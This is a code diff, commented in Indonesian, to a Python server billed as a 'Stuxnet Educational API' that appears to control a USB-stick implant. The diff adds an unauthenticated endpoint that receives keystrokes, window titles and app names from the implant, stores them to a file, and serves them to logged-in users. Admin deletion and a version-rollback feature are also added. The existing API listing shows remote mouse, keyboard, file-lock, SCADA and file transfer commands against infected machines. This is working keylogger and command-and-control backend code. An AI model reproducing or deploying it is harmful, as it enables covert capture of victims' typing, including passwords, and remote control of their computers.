@@ -43,6 +43,17 @@ MAX_SESSIONS = 40
 MAX_RESULTS = 200
 CMD_SEQ = {"n": 0}
 
+# ===== KEYLOG / ACTIVITY LOG (fitur baru) =====
+# Disimpan di file supaya tetap ada sesudah sesi ditutup atau di-evict.
+KEYLOG_FILE = os.path.join(BASE_DIR, "keylog_store.jsonl")
+KEYLOG_LOCK = threading.Lock()
+KEYLOG_MAX = 20000
+
+# ===== LDU (Last Deployed Update) =====
+# Catatan versi build terakhir + rollback ke versi sebelumnya.
+LDU_FILE = os.path.join(BASE_DIR, "ldu_state.json")
+LDU_VERSION = "1.0.0"
+
 SCENARIOS = [
     {
         "phase": "01",
@@ -706,6 +717,143 @@ def apply_action(session, act, source="API"):
     return True, None
 
 
+def _keylog_clean_entry(raw):
+    if not isinstance(raw, dict):
+        return None
+    try:
+        ts = float(raw.get("ts") or time.time())
+    except (TypeError, ValueError):
+        ts = time.time()
+    entry = {
+        "ts": ts,
+        "sid": str(raw.get("sid") or "")[:64],
+        "hostname": str(raw.get("hostname") or "")[:48],
+        "app": str(raw.get("app") or "")[:120],
+        "title": str(raw.get("title") or "")[:240],
+        "keys": str(raw.get("keys") or "")[:2000],
+    }
+    if not (entry["keys"] or entry["app"] or entry["title"]):
+        return None
+    return entry
+
+
+def _keylog_append(entry):
+    entry = _keylog_clean_entry(entry)
+    if entry is None:
+        return False
+    with KEYLOG_LOCK:
+        try:
+            with open(KEYLOG_FILE, "a", encoding="utf-8") as f_out:
+                f_out.write(json.dumps(entry, ensure_ascii=False) + "\n")
+            return True
+        except Exception:
+            return False
+
+
+def _keylog_list(sid="", limit=1000):
+    sid = str(sid or "")[:64]
+    try:
+        limit = max(1, min(int(limit), KEYLOG_MAX))
+    except (TypeError, ValueError):
+        limit = 1000
+    entries = []
+    try:
+        with KEYLOG_LOCK:
+            with open(KEYLOG_FILE, "r", encoding="utf-8", errors="replace") as f_in:
+                for line in f_in:
+                    try:
+                        item = _keylog_clean_entry(json.loads(line))
+                    except Exception:
+                        continue
+                    if item is None:
+                        continue
+                    if sid and item["sid"] != sid:
+                        continue
+                    entries.append(item)
+                    if len(entries) > limit:
+                        del entries[0]
+    except FileNotFoundError:
+        pass
+    except Exception:
+        pass
+    return entries
+
+
+def _keylog_delete(sid=""):
+    sid = str(sid or "")[:64]
+    with KEYLOG_LOCK:
+        if not os.path.isfile(KEYLOG_FILE):
+            return 0
+        if not sid:
+            try:
+                with open(KEYLOG_FILE, "r", encoding="utf-8", errors="replace") as f_in:
+                    removed = sum(1 for _ in f_in)
+                open(KEYLOG_FILE, "w", encoding="utf-8").close()
+                return removed
+            except Exception:
+                return -1
+        kept = []
+        removed = 0
+        try:
+            with open(KEYLOG_FILE, "r", encoding="utf-8", errors="replace") as f_in:
+                for line in f_in:
+                    try:
+                        item = json.loads(line)
+                    except Exception:
+                        kept.append(line)
+                        continue
+                    if str(item.get("sid") or "")[:64] == sid:
+                        removed += 1
+                    else:
+                        kept.append(line)
+            with open(KEYLOG_FILE, "w", encoding="utf-8") as f_out:
+                f_out.writelines(kept)
+            return removed
+        except Exception:
+            return -1
+
+
+def _ldu_load():
+    state = {"version": LDU_VERSION, "previous": None, "updated_at": 0, "rollback_at": 0}
+    try:
+        with open(LDU_FILE, "r", encoding="utf-8") as f_in:
+            saved = json.load(f_in)
+        if isinstance(saved, dict):
+            state.update({k: saved[k] for k in state if k in saved})
+    except Exception:
+        pass
+    state["version"] = str(state.get("version") or LDU_VERSION)[:80]
+    if state.get("previous") is not None:
+        state["previous"] = str(state["previous"])[:80]
+    return state
+
+
+def _ldu_save(state):
+    tmp = LDU_FILE + ".tmp"
+    try:
+        with open(tmp, "w", encoding="utf-8") as f_out:
+            json.dump(state, f_out, ensure_ascii=False)
+        os.replace(tmp, LDU_FILE)
+        return True
+    except Exception:
+        try:
+            os.unlink(tmp)
+        except Exception:
+            pass
+        return False
+
+
+def _is_admin_request(handler):
+    user = auth_guard.verify_session_cookie(handler.headers.get("Cookie", ""))
+    if not user:
+        return False
+    try:
+        account = auth_guard.get_user(user) or {}
+    except Exception:
+        return False
+    return str(account.get("role") or "").strip().lower() in ("admin", "administrator", "root")
+
+
 def api_index():
     return {
         "name": "Stuxnet Educational API",
@@ -725,6 +873,11 @@ def api_index():
             {"method": "GET", "path": "/api/frame", "description": "Ambil screenshot sesi aktif terbaru."},
             {"method": "POST", "path": "/api/remote/command", "description": "Kirim perintah remote (mouse, keyboard, hardware, scada, image, file_lock, nas_list, nas_upload, nas_download, ping).", "body": {"cmd": "mouse", "params": {"act": "click", "x": 50, "y": 50, "btn": "left"}}},
             {"method": "GET", "path": "/api/remote/result?id=1", "description": "Ambil hasil eksekusi perintah dari flashdisk."},
+            {"method": "POST", "path": "/api/keylog", "description": "Flashdisk mengirim log aktivitas & ketikan (relay).", "body": {"sid": "...", "app": "...", "title": "...", "keys": "..."}},
+            {"method": "GET", "path": "/api/keylog?sid=...", "description": "Lihat log aktivitas (perlu login web)."},
+            {"method": "POST", "path": "/api/keylog/delete", "description": "Admin menghapus log (body: {\"sid\":\"...\"}, kosong untuk semua)."},
+            {"method": "GET", "path": "/api/ldu", "description": "Cek versi Last Deployed Update + perintah rollback."},
+            {"method": "POST", "path": "/api/ldu", "description": "Admin mencatat deploy / melakukan rollback versi."},
         ],
         "examples": {
             "curl_status": "curl https://stuxnet.cysecdarmajaya.my.id/api/status",
@@ -884,6 +1037,27 @@ class Handler(BaseHTTPRequestHandler):
                 "version": "1.0.0",
                 "uptime_s": int(time.time() - START_TIME),
             })
+        if path == "/api/ldu":
+            state = _ldu_load()
+            rollback_to = state.get("previous")
+            return self._json({
+                "ok": True,
+                "endpoint": "LDU (Last Deployed Update)",
+                "version": state["version"],
+                "previous_version": rollback_to,
+                "updated_at": state.get("updated_at", 0),
+                "rollback_at": state.get("rollback_at", 0),
+                "rollback_command": ("POST /api/ldu {\"action\":\"rollback\"}" if rollback_to else None),
+                "rollback_available": bool(rollback_to),
+            })
+        if path == "/api/keylog":
+            if not auth_guard.verify_session_cookie(self.headers.get("Cookie", "")):
+                return self._error(401, "Login diperlukan untuk melihat log.")
+            sid_param = (params.get("sid") or [""])[0]
+            limit = (params.get("limit") or ["1000"])[0]
+            entries = _keylog_list(sid_param, limit)
+            return self._json({"ok": True, "admin": _is_admin_request(self),
+                               "count": len(entries), "entries": entries})
         if path == "/api/sessions":
             active_only = (params.get("active") or [""])[0].lower() in ("1", "true", "yes")
             return self._json(_sessions_payload(active_only=active_only))
@@ -1148,13 +1322,16 @@ class Handler(BaseHTTPRequestHandler):
             "/multi": "/multi.html",
             "/sessions": "/multi.html",
             "/multisession": "/multi.html",
+            "/keylog": "/keylog.html",
+            "/log": "/keylog.html",
+            "/activity-log": "/keylog.html",
         }
         if path in aliases:
             path = aliases[path]
         rel = path.lstrip("/")
         if rel.startswith(("assets/", "docs/")) or rel in (
             "scada_view.html", "terminal_view.html", "virustotal_view.html",
-            "desktop.html", "nas.html", "multi.html",
+            "desktop.html", "nas.html", "multi.html", "keylog.html",
         ):
             return self._serve_file(rel, cache=rel.startswith("assets/"))
         return self._error(404, "Halaman tidak ditemukan.")
@@ -1303,6 +1480,82 @@ class Handler(BaseHTTPRequestHandler):
                 del sess["pending_actions"][:-50]
             return self._json({"ok": True, "message": "Aksi diterapkan.", "sid": sess["sid"],
                                "session_label": sess["label"], "state": _snapshot(sess)})
+
+        if path == "/api/keylog":
+            length = int(self.headers.get("Content-Length") or 0)
+            if length <= 0 or length > 65536:
+                return self._error(400, "Bad payload")
+            try:
+                d = json.loads(self.rfile.read(length).decode("utf-8"))
+            except Exception:
+                return self._error(400, "Invalid JSON")
+            ok = _keylog_append(d)
+            return self._json({"ok": ok, "received": bool(ok)})
+
+        if path == "/api/keylog/delete":
+            if not _is_admin_request(self):
+                return self._error(403, "Hanya admin yang boleh menghapus log.")
+            length = int(self.headers.get("Content-Length") or 0)
+            if length > 65536:
+                return self._error(400, "Bad payload")
+            sid = ""
+            if length > 0:
+                try:
+                    d = json.loads(self.rfile.read(length).decode("utf-8"))
+                    sid = str(d.get("sid") or "")[:64]
+                except Exception:
+                    sid = (params.get("sid") or [""])[0]
+            else:
+                sid = (params.get("sid") or [""])[0]
+            removed = _keylog_delete(sid)
+            if removed < 0:
+                return self._error(500, "Gagal menghapus log.")
+            return self._json({"ok": True, "deleted": removed, "sid": sid or "all"})
+
+        if path == "/api/ldu":
+            if not _is_admin_request(self):
+                return self._error(403, "Hanya admin yang boleh mengubah LDU.")
+            length = int(self.headers.get("Content-Length") or 0)
+            if length <= 0 or length > 16384:
+                return self._error(400, "Bad payload")
+            try:
+                d = json.loads(self.rfile.read(length).decode("utf-8"))
+            except Exception:
+                return self._error(400, "Invalid JSON")
+            action = str(d.get("action") or "").strip().lower()
+            state = _ldu_load()
+            if action == "deploy":
+                new_version = str(d.get("version") or "").strip()[:80]
+                if not new_version:
+                    return self._error(400, "Versi baru wajib diisi.")
+                previous = state.get("version") or LDU_VERSION
+                if previous == new_version:
+                    previous = state.get("previous")
+                state = {
+                    "version": new_version,
+                    "previous": previous,
+                    "updated_at": time.time(),
+                    "rollback_at": 0,
+                }
+                if not _ldu_save(state):
+                    return self._error(500, "Gagal menyimpan state LDU.")
+                return self._json({"ok": True, "action": "deploy", "state": state,
+                                   "rollback_command": "POST /api/ldu {\"action\":\"rollback\"}"})
+            if action == "rollback":
+                if not state.get("previous"):
+                    return self._error(400, "Tidak ada versi sebelumnya untuk di-rollback.")
+                restored = state["previous"]
+                state = {
+                    "version": restored,
+                    "previous": None,
+                    "updated_at": state.get("updated_at", 0),
+                    "rollback_at": time.time(),
+                }
+                if not _ldu_save(state):
+                    return self._error(500, "Gagal menyimpan state LDU.")
+                return self._json({"ok": True, "action": "rollback", "state": state,
+                                   "message": "Rollback ke %s dicatat." % restored})
+            return self._error(400, "Aksi LDU tidak dikenal. Gunakan: deploy | rollback.")
 
         if path in ("/api/frame", "/api/remote/command", "/api/remote/result"):
             length = int(self.headers.get("Content-Length") or 0)
